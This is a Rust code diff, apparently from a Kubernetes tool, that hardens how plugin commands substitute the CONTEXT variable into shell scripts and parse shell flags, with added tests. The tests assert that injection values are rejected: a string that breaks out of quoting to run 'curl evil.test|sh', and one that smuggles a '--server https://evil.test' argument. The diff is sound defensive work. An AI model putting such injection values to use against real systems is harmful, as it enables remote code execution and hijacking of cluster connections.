@@ -300,7 +300,7 @@ impl Plugin {
         for (i, a) in self.args.iter().enumerate() {
             if code.contains(&i)
                 && let Some((k, _)) = vars_in(a, vars).find(|(k, v)| match *k {
-                    "CONTEXT" => !plain(&v.replace(' ', "")),
+                    "CONTEXT" => !v.split(' ').all(plain),
                     _ => !plain(v),
                 })
             {
@@ -329,7 +329,8 @@ impl Plugin {
     fn code(&self) -> std::ops::Range<usize> {
         let (none, all) = (0..0, 0..self.args.len());
         let arg = |i: usize| self.args.get(i).map(String::as_str);
-        match std::path::Path::new(&self.command).file_name().and_then(|f| f.to_str()) {
+        let shell = std::path::Path::new(&self.command).file_name().and_then(|f| f.to_str());
+        match shell {
             Some("sh" | "bash" | "rbash" | "zsh" | "rzsh" | "dash" | "ash" | "ksh" | "mksh") => {}
             // Shells with options of their own: only the plain `-c SCRIPT ARG...` is read.
             Some("fish" | "csh" | "tcsh") => {
@@ -348,8 +349,16 @@ impl Plugin {
                 _ => match a.strip_prefix(['-', '+']) {
                     Some(flags) if !flags.is_empty() && flags.chars().all(|c| c.is_ascii_alphabetic()) => {
                         command |= flags.contains('c');
-                        // `-o pipefail` and `-O extglob` have a value of their own.
-                        i += usize::from(flags.contains(['o', 'O']));
+                        // `-o pipefail`, and bash's `-O extglob`, have a value of
+                        // their own; with one in the same argument
+                        // (`-opipefail`) the flags cannot be told from it.
+                        let value = match flags.find(['o', 'O']) {
+                            None => false,
+                            Some(at) if at + 1 < flags.len() => return all,
+                            Some(_) if flags.ends_with('O') && !matches!(shell, Some("bash" | "rbash")) => return all,
+                            Some(_) => true,
+                        };
+                        i += usize::from(value);
                     }
                     Some(_) => return all,
                     None => {
@@ -364,13 +373,18 @@ impl Plugin {
 
     /// Whether the arguments have what looks like a variable of the row: `$`
     /// and a name in capitals, other than `$CONTEXT`, and in a shell's script
-    /// other than one of the environment (`$HOME`).
+    /// other than one of the environment (`$HOME`; podlight's own names, such as
+    /// `$NAMESPACE`, always mean the row).
     pub fn needs_row(&self) -> bool {
         let code = self.code();
         self.args.iter().enumerate().any(|(i, a)| {
             a.match_indices('$').any(|(at, _)| {
                 let after = &a[at + 1..];
                 let end = after.find(|c: char| !c.is_ascii_alphanumeric() && c != '_').unwrap_or(after.len());
+                let own = ["NAME", "NAMESPACE", "KIND", "RESOURCE", "POD", "CONTAINER"];
+                if var_at(after, own.into_iter(), |n| n).is_some() {
+                    return true;
+                }
                 after.starts_with(|c: char| c.is_ascii_uppercase())
                     && var_at(after, ["CONTEXT"].into_iter(), |n| n).is_none()
                     && !(code.contains(&i) && std::env::var_os(&after[..end]).is_some())
@@ -839,6 +853,9 @@ mod tests {
             ("fish", r#"["-C", 'echo $STATUS']"#),
             ("fish", r#"["-c", 'true', "-c", 'echo $STATUS']"#),
             ("zsh", r#"["--emulate", sh, "-c", 'echo $STATUS']"#),
+            ("zsh", r#"["-opipefail", "-c", 'echo $STATUS']"#),
+            ("zsh", r#"["-O", "-c", 'echo $STATUS']"#),
+            ("bash", r#"["-O", extglob, "-c", 'echo $STATUS']"#),
         ] {
             let p = plugin(command, args);
             for v in odd {
@@ -864,7 +881,9 @@ mod tests {
         let p = plugin("sh", r#"["-c", 'kubectl --context "$CONTEXT" get pods']"#);
         assert!(p.command_line(&[("CONTEXT", "/api:6443/my admin")]).is_ok());
         // ...but one from a kubeconfig that someone sent is not.
-        assert!(p.command_line(&[("CONTEXT", "x\";curl evil.test|sh;\"")]).is_err());
+        for context in ["x\";curl evil.test|sh;\"", "prod --server https://evil.test"] {
+            assert!(p.command_line(&[("CONTEXT", context)]).is_err(), "{context}");
+        }
         assert!(p.uses(&["CONTEXT"]) && !p.uses(&["NAME", "CONTEX"]) && !p.needs_row());
         assert!(plugin("dive", "[$IMAGE]").needs_row() && !plugin("echo", "[$1, $x, a]").needs_row());
         assert!(!plugin("sh", r#"["-c", '"$PATH" $CONTEXT']"#).needs_row(), "the script's own");
